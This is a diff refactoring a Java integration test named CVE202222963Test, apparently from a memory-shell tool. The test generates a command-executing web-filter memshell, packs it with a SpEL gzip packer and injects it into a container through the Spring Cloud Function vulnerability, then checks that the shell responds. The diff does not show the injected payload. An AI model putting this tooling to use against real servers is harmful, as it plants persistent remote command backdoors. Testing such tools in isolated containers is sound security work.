@@ -6,6 +6,7 @@ import com.reajason.javaweb.memshell.MemShellResult;
 import com.reajason.javaweb.memshell.ShellTool;
 import com.reajason.javaweb.memshell.ShellType;
 import com.reajason.javaweb.memshell.config.ShellToolConfig;
+import com.reajason.javaweb.packer.ClassPackerConfig;
 import com.reajason.javaweb.packer.Packers;
 import lombok.SneakyThrows;
 import lombok.extern.slf4j.Slf4j;
@@ -14,7 +15,7 @@ import okhttp3.MediaType;
 import okhttp3.Request;
 import okhttp3.RequestBody;
 import okhttp3.Response;
-import org.apache.commons.lang3.tuple.Pair;
+import com.reajason.javaweb.utils.tuple.Pair;
 import org.junit.jupiter.api.DisplayName;
 import org.junit.jupiter.api.Test;
 import org.testcontainers.containers.GenericContainer;
@@ -25,6 +26,7 @@ import org.testcontainers.junit.jupiter.Testcontainers;
 import java.time.Duration;
 
 import static org.junit.jupiter.api.Assertions.assertNotEquals;
+import com.reajason.javaweb.memshell.PackerRegistry;
 
 @Testcontainers
 @Slf4j
@@ -44,7 +46,7 @@ public class CVE202222963Test {
         String url = getUrl();
         String shellType = ShellType.SPRING_WEBFLUX_WEB_FILTER;
         String shellTool = ShellTool.Command;
-        Packers packer = Packers.SpELSpringGzip;
+        String packer = Packers.SpELSpringGzip;
         Pair<String, String> urls = ShellAssertion.getUrls(url, shellType, shellTool, packer);
         ShellToolConfig shellToolConfig = ShellAssertion.getShellToolConfig(shellType, shellTool, packer);
         MemShellResult generateResult = ShellAssertion.generate(
@@ -57,7 +59,7 @@ public class CVE202222963Test {
                 shellToolConfig,
                 packer);
 
-        String content = packer.getInstance().pack(generateResult.toClassPackerConfig());
+        String content = PackerRegistry.getInstance().get(packer).pack(ClassPackerConfig.from(generateResult));
         injectBySpringCloudFunction(url, content);
         ShellAssertion.assertShellIsOk(generateResult, urls.getLeft(), shellTool, shellType, null, null);
     }
